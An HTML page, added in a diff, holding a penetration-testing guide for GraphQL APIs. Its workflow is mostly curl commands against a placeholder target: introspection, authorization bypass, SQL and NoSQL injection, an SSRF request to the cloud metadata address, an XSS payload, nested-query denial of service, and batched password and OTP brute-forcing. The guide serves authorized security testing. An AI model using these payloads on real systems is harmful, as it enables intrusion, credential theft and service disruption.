@@ -1,0 +1,379 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Performing GraphQL Security Assessment | risks.dev</title>
+<meta name="description" content="Assessing GraphQL API endpoints for introspection leaks, injection attacks, authorization flaws, and denial-of-service vulnerabilities during...">
+<link rel="canonical" href="https://risks.dev/wiki/guides/performing-graphql-security-assessment">
+<meta property="og:title" content="Performing GraphQL Security Assessment | risks.dev">
+<meta property="og:description" content="Assessing GraphQL API endpoints for introspection leaks, injection attacks, authorization flaws, and denial-of-service vulnerabilities during...">
+<meta property="og:url" content="https://risks.dev/wiki/guides/performing-graphql-security-assessment">
+<meta property="og:type" content="website">
+<meta name="agent:instructions" content="Use this search API to find security guides on this site with keywords, instead of crawling individual pages. Results are returned in Markdown.">
+<meta name="agent:endpoint" content="https://risks.dev/.well-known/search?q={query}">
+<meta name="agent:method" content="GET">
+<meta name="agent:documentation" content="https://developers.cloudflare.com/ai-search/how-to/search-for-agents/">
+<link rel="icon" href="/favicon.svg" type="image/svg+xml">
+<link rel="stylesheet" href="/site.css">
+<script src="/webmcp.js" defer></script>
+</head>
+<body>
+<a class="skip" href="#main">Skip to content</a>
+<header class="top wrap">
+  <a class="brand" href="/"><img src="/favicon.svg" alt="" width="28" height="28">risks.dev</a>
+  <nav aria-label="Main"><a href="/#connect">Connect</a><a href="/wiki">Wiki</a><a href="/support">Support</a></nav>
+</header>
+<main id="main">
+<article class="wrap prose wiki">
+<nav class="crumbs" aria-label="Breadcrumb"><a href="/wiki">Wiki</a> <span aria-hidden="true">/</span> <a href="/wiki/guides">Guides</a> <span aria-hidden="true">/</span> <a href="/wiki/subjects/web-application-security">Web application security</a></nav>
+<h1>Performing GraphQL Security Assessment</h1>
+<p class="lead">Assessing GraphQL API endpoints for introspection leaks, injection attacks, authorization flaws, and denial-of-service vulnerabilities during authorized security tests.</p>
+<p class="notice"><strong>Authorized testing only.</strong> This guide covers attack or security testing techniques. Use it only on systems you own or have written permission to test.</p>
+<details class="toc"><summary>On this page</summary><ul><li><a href="#s-when-to-use">When to Use</a></li><li><a href="#s-prerequisites">Prerequisites</a></li><li><a href="#s-workflow">Workflow</a></li><li><a href="#s-key-concepts">Key Concepts</a></li><li><a href="#s-tools-systems">Tools &amp; Systems</a></li><li><a href="#s-common-scenarios">Common Scenarios</a></li><li><a href="#s-output-format">Output Format</a></li></ul></details>
+<blockquote>
+<p><strong>Note from risks.dev:</strong> We changed this guide on December 18, 2026: corrected the graphql-cop install.</p>
+</blockquote>
+<h2 id="s-when-to-use">When to Use</h2>
+<ul>
+<li>During authorized penetration tests when the target application uses a GraphQL API</li>
+<li>When assessing single-page applications (React, Vue, Angular) that communicate via GraphQL</li>
+<li>For evaluating mobile app backends that expose GraphQL endpoints</li>
+<li>When testing microservice architectures with a GraphQL gateway or federation</li>
+<li>During bug bounty programs targeting GraphQL-based APIs</li>
+</ul>
+<h2 id="s-prerequisites">Prerequisites</h2>
+<ul>
+<li><strong>Authorization</strong>: Written penetration testing agreement for the target</li>
+<li><strong>Burp Suite Professional</strong>: With InQL extension for GraphQL scanning</li>
+<li><strong>GraphQL Voyager</strong>: Schema visualization tool</li>
+<li><strong>InQL Scanner</strong>: Burp extension for GraphQL introspection and query generation</li>
+<li><strong>Altair GraphQL Client</strong>: Desktop GraphQL client for interactive testing</li>
+<li><strong>clairvoyance</strong>: GraphQL schema enumeration when introspection is disabled</li>
+<li><strong>curl</strong>: For manual GraphQL query submission</li>
+</ul>
+<h2 id="s-workflow">Workflow</h2>
+<h3 id="s-step-1-discover-and-fingerprint-graphql-endpoints">Step 1: Discover and Fingerprint GraphQL Endpoints</h3>
+<p>Locate GraphQL endpoints and confirm GraphQL is running.</p>
+<pre tabindex="0"><code># Common GraphQL endpoint paths
+for path in graphql graphiql playground query gql api/graphql \
+  v1/graphql v2/graphql graphql/console; do
+  status=$(curl -s -o /dev/null -w &quot;%{http_code}&quot; \
+    -X POST -H &quot;Content-Type: application/json&quot; \
+    -d '{&quot;query&quot;:&quot;{__typename}&quot;}' \
+    &quot;https://target.example.com/$path&quot;)
+  echo &quot;$path: $status&quot;
+done
+
+# Check for GraphQL IDEs (GraphiQL, Playground)
+curl -s &quot;https://target.example.com/graphiql&quot; | grep -i &quot;graphiql&quot;
+curl -s &quot;https://target.example.com/graphql/playground&quot; | grep -i &quot;playground&quot;
+
+# Fingerprint GraphQL engine
+curl -s -X POST \
+  -H &quot;Content-Type: application/json&quot; \
+  -d '{&quot;query&quot;:&quot;{__typename}&quot;}' \
+  &quot;https://target.example.com/graphql&quot;
+# Response varies by engine: Apollo returns &quot;Query&quot;, Hasura returns &quot;query_root&quot;
+
+# Check for WebSocket GraphQL subscriptions
+# ws://target.example.com/graphql (or wss://)</code></pre>
+<h3 id="s-step-2-perform-schema-introspection">Step 2: Perform Schema Introspection</h3>
+<p>Extract the full GraphQL schema to understand the API surface.</p>
+<pre tabindex="0"><code># Full introspection query
+curl -s -X POST \
+  -H &quot;Content-Type: application/json&quot; \
+  -d '{&quot;query&quot;:&quot;{ __schema { types { name kind fields { name type { name kind ofType { name kind } } } } mutationType { fields { name } } queryType { fields { name } } subscriptionType { fields { name } } } }&quot;}' \
+  &quot;https://target.example.com/graphql&quot; | jq .
+
+# Comprehensive introspection query
+curl -s -X POST \
+  -H &quot;Content-Type: application/json&quot; \
+  -d '{&quot;query&quot;:&quot;query IntrospectionQuery{__schema{queryType{name}mutationType{name}subscriptionType{name}types{...FullType}directives{name description locations args{...InputValue}}}}fragment FullType on __Type{kind name description fields(includeDeprecated:true){name description args{...InputValue}type{...TypeRef}isDeprecated deprecationReason}inputFields{...InputValue}interfaces{...TypeRef}enumValues(includeDeprecated:true){name description isDeprecated deprecationReason}possibleTypes{...TypeRef}}fragment InputValue on __InputValue{name description type{...TypeRef}defaultValue}fragment TypeRef on __Type{kind name ofType{kind name ofType{kind name ofType{kind name ofType{kind name ofType{kind name ofType{kind name}}}}}}}&quot;}' \
+  &quot;https://target.example.com/graphql&quot; | jq . &gt; schema.json
+
+# If introspection is disabled, use clairvoyance for schema enumeration
+python3 -m clairvoyance \
+  -u &quot;https://target.example.com/graphql&quot; \
+  -w /usr/share/seclists/Discovery/Web-Content/graphql-field-names.txt \
+  -o discovered-schema.json
+
+# Visualize the schema using GraphQL Voyager
+# Upload schema.json to https://graphql-kit.com/graphql-voyager/</code></pre>
+<h3 id="s-step-3-test-authorization-on-queries-and-mutations">Step 3: Test Authorization on Queries and Mutations</h3>
+<p>Verify that access control is enforced at the field and object level.</p>
+<pre tabindex="0"><code># Test querying all users (should require admin)
+curl -s -X POST \
+  -H &quot;Content-Type: application/json&quot; \
+  -H &quot;Authorization: Bearer $USER_TOKEN&quot; \
+  -d '{&quot;query&quot;:&quot;{ users { id email role passwordHash } }&quot;}' \
+  &quot;https://target.example.com/graphql&quot; | jq .
+
+# Test accessing sensitive fields on own user
+curl -s -X POST \
+  -H &quot;Content-Type: application/json&quot; \
+  -H &quot;Authorization: Bearer $USER_TOKEN&quot; \
+  -d '{&quot;query&quot;:&quot;{ user(id: 1) { id email ssn creditCard internalNotes } }&quot;}' \
+  &quot;https://target.example.com/graphql&quot; | jq .
+
+# Test mutation authorization (admin-only actions with user token)
+curl -s -X POST \
+  -H &quot;Content-Type: application/json&quot; \
+  -H &quot;Authorization: Bearer $USER_TOKEN&quot; \
+  -d '{&quot;query&quot;:&quot;mutation { deleteUser(id: 2) { success } }&quot;}' \
+  &quot;https://target.example.com/graphql&quot; | jq .
+
+curl -s -X POST \
+  -H &quot;Content-Type: application/json&quot; \
+  -H &quot;Authorization: Bearer $USER_TOKEN&quot; \
+  -d '{&quot;query&quot;:&quot;mutation { updateUserRole(userId: 1, role: ADMIN) { id role } }&quot;}' \
+  &quot;https://target.example.com/graphql&quot; | jq .
+
+# Test without any authentication
+curl -s -X POST \
+  -H &quot;Content-Type: application/json&quot; \
+  -d '{&quot;query&quot;:&quot;{ users { id email } }&quot;}' \
+  &quot;https://target.example.com/graphql&quot; | jq .</code></pre>
+<h3 id="s-step-4-test-for-injection-vulnerabilities">Step 4: Test for Injection Vulnerabilities</h3>
+<p>Assess GraphQL queries for SQL injection, NoSQL injection, and other injection types.</p>
+<pre tabindex="0"><code># SQL injection in GraphQL arguments
+curl -s -X POST \
+  -H &quot;Content-Type: application/json&quot; \
+  -H &quot;Authorization: Bearer $TOKEN&quot; \
+  -d '{&quot;query&quot;:&quot;{ user(name: \&quot;admin\\\&quot; OR 1=1--\&quot;) { id email } }&quot;}' \
+  &quot;https://target.example.com/graphql&quot; | jq .
+
+# NoSQL injection (MongoDB)
+curl -s -X POST \
+  -H &quot;Content-Type: application/json&quot; \
+  -H &quot;Authorization: Bearer $TOKEN&quot; \
+  -d '{&quot;query&quot;:&quot;{ users(filter: {email: {$ne: \&quot;\&quot;}}) { id email } }&quot;}' \
+  &quot;https://target.example.com/graphql&quot; | jq .
+
+# Test for SSRF via GraphQL
+curl -s -X POST \
+  -H &quot;Content-Type: application/json&quot; \
+  -H &quot;Authorization: Bearer $TOKEN&quot; \
+  -d '{&quot;query&quot;:&quot;mutation { importData(url: \&quot;http://169.254.169.254/latest/meta-data/\&quot;) { result } }&quot;}' \
+  &quot;https://target.example.com/graphql&quot; | jq .
+
+# Test for stored XSS via mutations
+curl -s -X POST \
+  -H &quot;Content-Type: application/json&quot; \
+  -H &quot;Authorization: Bearer $TOKEN&quot; \
+  -d '{&quot;query&quot;:&quot;mutation { updateProfile(bio: \&quot;&lt;script&gt;alert(1)&lt;/script&gt;\&quot;) { id bio } }&quot;}' \
+  &quot;https://target.example.com/graphql&quot; | jq .
+
+# GraphQL directive injection
+curl -s -X POST \
+  -H &quot;Content-Type: application/json&quot; \
+  -d '{&quot;query&quot;:&quot;{ user(id: 1) { email @deprecated } }&quot;}' \
+  &quot;https://target.example.com/graphql&quot; | jq .</code></pre>
+<h3 id="s-step-5-test-for-denial-of-service-attacks">Step 5: Test for Denial of Service Attacks</h3>
+<p>Assess query complexity limits and resource consumption controls.</p>
+<pre tabindex="0"><code># Deep nesting attack (query depth)
+curl -s -X POST \
+  -H &quot;Content-Type: application/json&quot; \
+  -H &quot;Authorization: Bearer $TOKEN&quot; \
+  -d '{&quot;query&quot;:&quot;{ users { friends { friends { friends { friends { friends { friends { friends { name } } } } } } } } }&quot;}' \
+  &quot;https://target.example.com/graphql&quot; | jq .
+
+# Width attack (requesting many fields)
+curl -s -X POST \
+  -H &quot;Content-Type: application/json&quot; \
+  -H &quot;Authorization: Bearer $TOKEN&quot; \
+  -d '{&quot;query&quot;:&quot;{ u1: user(id:1){email} u2: user(id:2){email} u3: user(id:3){email} u4: user(id:4){email} u5: user(id:5){email} u6: user(id:6){email} u7: user(id:7){email} u8: user(id:8){email} u9: user(id:9){email} u10: user(id:10){email} }&quot;}' \
+  &quot;https://target.example.com/graphql&quot; | jq .
+
+# Batch query attack
+curl -s -X POST \
+  -H &quot;Content-Type: application/json&quot; \
+  -H &quot;Authorization: Bearer $TOKEN&quot; \
+  -d '[{&quot;query&quot;:&quot;{ user(id:1){email} }&quot;},{&quot;query&quot;:&quot;{ user(id:2){email} }&quot;},{&quot;query&quot;:&quot;{ user(id:3){email} }&quot;},{&quot;query&quot;:&quot;{ user(id:4){email} }&quot;},{&quot;query&quot;:&quot;{ user(id:5){email} }&quot;}]' \
+  &quot;https://target.example.com/graphql&quot; | jq .
+
+# Fragment-based circular reference
+curl -s -X POST \
+  -H &quot;Content-Type: application/json&quot; \
+  -d '{&quot;query&quot;:&quot;{ users { ...A } } fragment A on User { friends { ...B } } fragment B on User { friends { ...A } }&quot;}' \
+  &quot;https://target.example.com/graphql&quot; | jq .
+
+# Test for unbounded pagination
+curl -s -X POST \
+  -H &quot;Content-Type: application/json&quot; \
+  -H &quot;Authorization: Bearer $TOKEN&quot; \
+  -d '{&quot;query&quot;:&quot;{ users(first: 1000000) { id email } }&quot;}' \
+  &quot;https://target.example.com/graphql&quot; | jq '.data.users | length'</code></pre>
+<h3 id="s-step-6-test-batching-for-authentication-bypass">Step 6: Test Batching for Authentication Bypass</h3>
+<p>Use query batching to brute-force credentials or bypass rate limiting.</p>
+<pre tabindex="0"><code># Batch login attempts to bypass rate limiting
+curl -s -X POST \
+  -H &quot;Content-Type: application/json&quot; \
+  -d '[
+    {&quot;query&quot;:&quot;mutation{login(email:\&quot;admin@target.com\&quot;,password:\&quot;password1\&quot;){token}}&quot;},
+    {&quot;query&quot;:&quot;mutation{login(email:\&quot;admin@target.com\&quot;,password:\&quot;password2\&quot;){token}}&quot;},
+    {&quot;query&quot;:&quot;mutation{login(email:\&quot;admin@target.com\&quot;,password:\&quot;password3\&quot;){token}}&quot;},
+    {&quot;query&quot;:&quot;mutation{login(email:\&quot;admin@target.com\&quot;,password:\&quot;admin123\&quot;){token}}&quot;},
+    {&quot;query&quot;:&quot;mutation{login(email:\&quot;admin@target.com\&quot;,password:\&quot;letmein\&quot;){token}}&quot;}
+  ]' \
+  &quot;https://target.example.com/graphql&quot; | jq .
+
+# Batch OTP verification attempts
+curl -s -X POST \
+  -H &quot;Content-Type: application/json&quot; \
+  -d '[
+    {&quot;query&quot;:&quot;mutation{verifyOTP(code:\&quot;000000\&quot;){success}}&quot;},
+    {&quot;query&quot;:&quot;mutation{verifyOTP(code:\&quot;000001\&quot;){success}}&quot;},
+    {&quot;query&quot;:&quot;mutation{verifyOTP(code:\&quot;000002\&quot;){success}}&quot;},
+    {&quot;query&quot;:&quot;mutation{verifyOTP(code:\&quot;000003\&quot;){success}}&quot;},
+    {&quot;query&quot;:&quot;mutation{verifyOTP(code:\&quot;000004\&quot;){success}}&quot;}
+  ]' \
+  &quot;https://target.example.com/graphql&quot; | jq .
+
+# Alias-based batching (same operation, different aliases)
+curl -s -X POST \
+  -H &quot;Content-Type: application/json&quot; \
+  -d '{&quot;query&quot;:&quot;mutation { a1:login(email:\&quot;admin@test.com\&quot;,password:\&quot;pass1\&quot;){token} a2:login(email:\&quot;admin@test.com\&quot;,password:\&quot;pass2\&quot;){token} a3:login(email:\&quot;admin@test.com\&quot;,password:\&quot;pass3\&quot;){token} }&quot;}' \
+  &quot;https://target.example.com/graphql&quot; | jq .</code></pre>
+<h2 id="s-key-concepts">Key Concepts</h2>
+<div class="table" tabindex="0"><table>
+<thead>
+<tr>
+<th>Concept</th>
+<th>Description</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><strong>Introspection</strong></td>
+<td>GraphQL feature that exposes the full schema, types, fields, and mutations</td>
+</tr>
+<tr>
+<td><strong>Query Depth</strong></td>
+<td>The nesting level of a GraphQL query; deep queries can cause DoS</td>
+</tr>
+<tr>
+<td><strong>Query Complexity</strong></td>
+<td>A score calculated from the cost of resolving each field in a query</td>
+</tr>
+<tr>
+<td><strong>Batching</strong></td>
+<td>Sending multiple queries in a single HTTP request for parallel execution</td>
+</tr>
+<tr>
+<td><strong>Aliases</strong></td>
+<td>GraphQL feature allowing the same field to be queried multiple times with different arguments</td>
+</tr>
+<tr>
+<td><strong>Fragments</strong></td>
+<td>Reusable field selections that can cause circular references if not validated</td>
+</tr>
+<tr>
+<td><strong>N+1 Problem</strong></td>
+<td>Unoptimized resolvers causing exponential database queries for nested fields</td>
+</tr>
+<tr>
+<td><strong>Field-level Authorization</strong></td>
+<td>Access control applied to individual fields rather than entire types</td>
+</tr>
+</tbody></table></div>
+<h2 id="s-tools-systems">Tools &amp; Systems</h2>
+<div class="table" tabindex="0"><table>
+<thead>
+<tr>
+<th>Tool</th>
+<th>Purpose</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><strong>InQL (Burp Extension)</strong></td>
+<td>GraphQL introspection scanner and query generator for Burp Suite</td>
+</tr>
+<tr>
+<td><strong>GraphQL Voyager</strong></td>
+<td>Interactive schema visualization tool</td>
+</tr>
+<tr>
+<td><strong>Altair GraphQL Client</strong></td>
+<td>Desktop GraphQL IDE for crafting and testing queries</td>
+</tr>
+<tr>
+<td><strong>clairvoyance</strong></td>
+<td>Schema enumeration when introspection is disabled</td>
+</tr>
+<tr>
+<td><strong>graphql-cop</strong></td>
+<td>GraphQL security auditing tool (<code>git clone https://github.com/dolevf/graphql-cop.git</code>, then <code>pip install -r graphql-cop/requirements.txt</code>)</td>
+</tr>
+<tr>
+<td><strong>BatchQL</strong></td>
+<td>GraphQL batching attack tool for rate limit bypass</td>
+</tr>
+</tbody></table></div>
+<h2 id="s-common-scenarios">Common Scenarios</h2>
+<h3 id="s-scenario-1-introspection-exposes-internal-schema">Scenario 1: Introspection Exposes Internal Schema</h3>
+<p>Introspection is enabled in production, revealing internal types like <code>AdminSettings</code>, <code>InternalUser</code>, and mutations like <code>deleteAllUsers</code>. This provides a complete roadmap for further attacks.</p>
+<h3 id="s-scenario-2-missing-field-level-authorization">Scenario 2: Missing Field-Level Authorization</h3>
+<p>The <code>User</code> type exposes <code>passwordHash</code>, <code>ssn</code>, and <code>internalNotes</code> fields. While the frontend only queries <code>name</code> and <code>email</code>, any authenticated user can request sensitive fields directly.</p>
+<h3 id="s-scenario-3-batch-login-bypass">Scenario 3: Batch Login Bypass</h3>
+<p>The GraphQL endpoint accepts batch queries. By sending 1000 login mutation attempts in a single HTTP request, an attacker bypasses IP-based rate limiting that only counts HTTP requests.</p>
+<h3 id="s-scenario-4-nested-query-dos">Scenario 4: Nested Query DoS</h3>
+<p>A social network API allows querying <code>friends { friends { friends { ... } } }</code> up to unlimited depth. A 10-level nested query causes the server to process millions of database queries, resulting in denial of service.</p>
+<h2 id="s-output-format">Output Format</h2>
+<pre tabindex="0"><code>## GraphQL Security Assessment Report
+
+**Target**: https://target.example.com/graphql
+**Engine**: Apollo Server 4.x
+**Assessment Date**: 2024-01-15
+
+### Findings Summary
+| Finding | Severity | Status |
+|---------|----------|--------|
+| Introspection enabled in production | Medium | VULNERABLE |
+| Missing field-level authorization | High | VULNERABLE |
+| No query depth limit | High | VULNERABLE |
+| Batch query rate limit bypass | High | VULNERABLE |
+| GraphiQL IDE exposed | Low | VULNERABLE |
+| SQL injection in user query | Critical | VULNERABLE |
+| CSRF on mutations | Medium | PASS (custom header required) |
+
+### Critical: SQL Injection via user Query
+**Location**: `user(name: String)` query argument
+**Payload**: `{ user(name: &quot;' OR 1=1--&quot;) { id email role } }`
+**Impact**: Full database read access via GraphQL interface
+
+### High: Batch Authentication Bypass
+**Location**: POST /graphql (array body)
+**Payload**: Array of 100 login mutations in single request
+**Impact**: Rate limiting bypassed; 100 password attempts per HTTP request
+
+### Recommendation
+1. Disable introspection in production environments
+2. Implement field-level authorization on all sensitive fields
+3. Set query depth limit (max 7-10 levels)
+4. Set query complexity limit and cost analysis
+5. Disable or rate-limit batch queries
+6. Remove GraphiQL/Playground from production
+7. Parameterize all database queries in resolvers</code></pre>
+
+<h2 id="about-this-guide">About this guide</h2>
+<ul>
+<li>Subject: <a href="/wiki/subjects/web-application-security">Web application security</a></li>
+<li>Name to use with <a href="/wiki/mcp-tools#get_skill">get_skill</a>: <code>performing-graphql-security-assessment</code></li>
+<li>MITRE ATT&amp;CK: T1190, T1059.007, T1505.003, T1083, T1055</li>
+<li>NIST CSF: PR.PS-01, ID.RA-01, PR.DS-10, DE.CM-01</li>
+<li>Tools: <a href="/wiki/security-tools#t-inql-burp-extension">InQL (Burp Extension)</a>, <a href="/wiki/security-tools#t-graphql-voyager">GraphQL Voyager</a>, <a href="/wiki/security-tools#t-altair-graphql-client">Altair GraphQL Client</a>, <a href="/wiki/security-tools#t-clairvoyance">Clairvoyance</a>, <a href="/wiki/security-tools#t-graphql-cop">graphql-cop</a>, <a href="/wiki/security-tools#t-batchql">BatchQL</a></li>
+<li><a href="/skills/performing-graphql-security-assessment/SKILL.md">Markdown file</a></li>
+</ul>
+<p>From <a href="https://github.com/mukul975/Anthropic-Cybersecurity-Skills">Anthropic-Cybersecurity-Skills</a> by mukul975, <a href="/LICENSE.txt">Apache 2.0</a>. It can be wrong or out of date, so review commands before running them.</p>
+<h2 id="related-guides">Related guides</h2>
+<ul><li><a href="/wiki/guides/performing-graphql-introspection-attack">Performing GraphQL Introspection Attack</a> <span class="badge">Authorized testing</span></li><li><a href="/wiki/guides/testing-api-security-with-owasp-top-10">Testing API Security with OWASP Top 10</a> <span class="badge">Authorized testing</span></li><li><a href="/wiki/guides/performing-graphql-depth-limit-attack">Performing GraphQL Depth Limit Attack</a> <span class="badge">Authorized testing</span></li><li><a href="/wiki/guides/conducting-api-security-testing">Conducting API Security Testing</a> <span class="badge">Authorized testing</span></li><li><a href="/wiki/guides/exploiting-http-request-smuggling">Exploiting HTTP Request Smuggling</a> <span class="badge">Authorized testing</span></li></ul>
+</article>
+</main>
+<footer>
+  <div class="wrap">
+    <p>Skill guides: <a href="https://github.com/mukul975/Anthropic-Cybersecurity-Skills">Anthropic-Cybersecurity-Skills</a> by mukul975, used under the <a href="/LICENSE.txt">Apache 2.0 license</a>. risks.dev is an independent project and isn't affiliated with Anthropic.</p>
+    <nav aria-label="Footer"><a href="/support">Support</a><a href="/privacy">Privacy</a><a href="/llms.txt">llms.txt</a></nav>
+  </div>
+</footer>
+</body>
+</html>
